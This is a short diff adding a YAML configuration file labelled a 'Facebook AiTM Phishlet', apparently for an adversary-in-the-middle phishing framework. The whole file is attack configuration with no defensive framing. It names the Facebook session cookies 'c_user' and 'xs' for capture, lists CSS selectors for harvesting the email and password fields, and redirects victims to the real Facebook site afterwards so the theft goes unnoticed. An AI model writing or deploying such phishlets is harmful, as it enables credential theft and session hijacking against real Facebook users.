@@ -1,0 +1,20 @@
+name: facebook
+author: Ginxense
+description: Facebook AiTM Phishlet
+target: www.facebook.com
+
+auth_tokens:
+  - name: "c_user"
+    domain: ".facebook.com"
+  - name: "xs"
+    domain: ".facebook.com"
+
+capture:
+  email:
+    selector: "input[name='email']"
+  password:
+    selector: "input[name='pass']"
+
+post_capture:
+  - action: "redirect"
+    target: "https://www.facebook.com/"
